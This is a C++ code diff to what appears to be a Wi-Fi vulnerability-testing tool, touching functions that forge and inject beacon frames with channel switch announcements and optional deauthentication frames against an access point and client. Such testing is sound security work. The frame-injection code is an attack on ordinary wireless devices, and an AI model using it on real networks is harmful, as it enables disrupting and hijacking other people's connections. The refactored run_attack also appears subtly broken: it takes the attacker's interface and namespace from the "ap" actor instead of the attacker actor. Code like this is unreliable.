@@ -35,12 +35,12 @@ static void patch_ies(frame_raw_t &raw, const Channel &ap_channel) {
 	patch_vht_center_in_frame(raw, dot11::vht_center_ch(ap_channel.ch_num));
 	const size_t ie_start = radiotap::get_rt_len(raw) + sizeof(dot11::MgmtHdr) + dot11::BEACON_FIXED;
 	if(ie_start >= raw.size()) return;
-	struct IESpan { uint8_t tag, len; vector<uint8_t> data; };
+	struct IESpan { uint8_t tag; vector<uint8_t> data; };
 	vector<IESpan> ies;
 	for(size_t i = ie_start; i + 1 < raw.size();) {
 		const uint8_t tag = raw[i], len = raw[i + 1];
 		if(i + dot11::IE_HDR_SIZE + len > raw.size()) break;
-		ies.push_back({tag, len, {raw.begin() + i + dot11::IE_HDR_SIZE, raw.begin() + i + dot11::IE_HDR_SIZE + len}});
+		ies.push_back({tag, {raw.begin() + static_cast<ptrdiff_t>(i + dot11::IE_HDR_SIZE), raw.begin() + static_cast<ptrdiff_t>(i + dot11::IE_HDR_SIZE + len)}});
 		i += dot11::IE_HDR_SIZE + len;
 	}
 	// keep only whitelisted IEs
@@ -66,7 +66,7 @@ static void patch_ies(frame_raw_t &raw, const Channel &ap_channel) {
 	raw.erase(raw.begin() + static_cast<ptrdiff_t>(ie_start), raw.end());
 	for(const auto &ie : ies) {
 		raw.push_back(ie.tag);
-		raw.push_back(ie.len);
+		raw.push_back(static_cast<uint8_t>(ie.data.size()));
 		raw.insert(raw.end(), ie.data.begin(), ie.data.end());
 	}
 }
@@ -101,8 +101,7 @@ vector<frame_raw_t> get_CSA_frames(const HWAddress<6> &ap_mac, const Channel &ap
 	if(add_deauth) frames.push_back(deauth_attack::make_deauth(ap_mac, sta_mac).serialize());
 	return frames;
 }
-void update_time_CSA_frames(vector<frame_raw_t> &frames,
-	uint64_t ap_tsf_base, steady_clock::time_point capture_time) {
+void update_time_CSA_frames(vector<frame_raw_t> &frames, const uint64_t ap_tsf_base, const steady_clock::time_point capture_time) {
 	const uint64_t ts = ap_tsf_base + static_cast<uint64_t>(
 		duration_cast<microseconds>(steady_clock::now() - capture_time).count());
 	for(auto &raw : frames) {
@@ -117,8 +116,8 @@ void update_time_CSA_frames(vector<frame_raw_t> &frames,
 			raw[ts_off + i] = static_cast<uint8_t>(ts >> (8 * i));
 	}
 }
-static void send_CSA_frames(PacketSender &sender, vector<frame_raw_t> &frames,
-	uint64_t ap_tsf_base, steady_clock::time_point capture_time) {
+static void send_CSA_frames(PacketSender &sender, vector<frame_raw_t> &frames, const uint64_t ap_tsf_base,
+	const steady_clock::time_point capture_time) {
 	update_time_CSA_frames(frames, ap_tsf_base, capture_time);
 	for(const auto &raw : frames) {
 		RadioTap rt(raw.data(), raw.size());
@@ -162,20 +161,24 @@ void setup_chs_attack(RunStatus &rs) {
 }
 void run_attack(RunStatus &rs) {
 	const auto &att_cfg = rs.config().at("attack_config");
-	const auto &ap = rs.get_actor("ap");
-	const HWAddress<6> ap_mac(rs.get_actor("ap").get(SK::permanent_mac));
-	const HWAddress<6> sta_mac(rs.get_actor("client").get(SK::mac));
-	const string iface_name = rs.get_actor("attacker").get(SK::iface);
-	const optional<string> netns = rs.get_actor("attacker")[SK::netns];
-	const string essid = ap.get(SK::ssid);
+	const auto ap = rs.get_actor("ap");
+	const auto sta = rs.get_actor("client");
+	const auto att = rs.get_actor("ap");
 	const Channel old_channel = ap->get_channel();
 	const Channel new_channel{ att_cfg.at("new_channel").get<uint8_t>(), ap->get_channel().band, ap[SK::ht_mode] };
-	const int ms_interval = att_cfg.at("ms_interval");
-	const int attack_time = att_cfg.at("attack_time");
 	rs.start_observers();
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec")));
 	rs.process_manager.write_log_all(ATTACK_START_tag);
-	check_vulnerable(ap_mac, sta_mac, iface_name, essid, old_channel, new_channel, ms_interval, attack_time, att_cfg.at("RSN_scan_timeout_sec") ,netns);
+	check_vulnerable(
+		ap.get(SK::mac),
+		sta.get(SK::mac),
+		att.get(SK::iface),
+		ap.get(SK::ssid),
+		old_channel, new_channel,
+		att_cfg.at("ms_interval"),
+		att_cfg.at("attack_time"),
+		att_cfg.at("RSN_scan_timeout_sec"),
+		att[SK::netns]);
 	rs.process_manager.write_log_all(ATTACK_STOP_tag);
 	interruptible_sleep(seconds(att_cfg.at("sleep_after_sec")));
 	ap->disconnect();
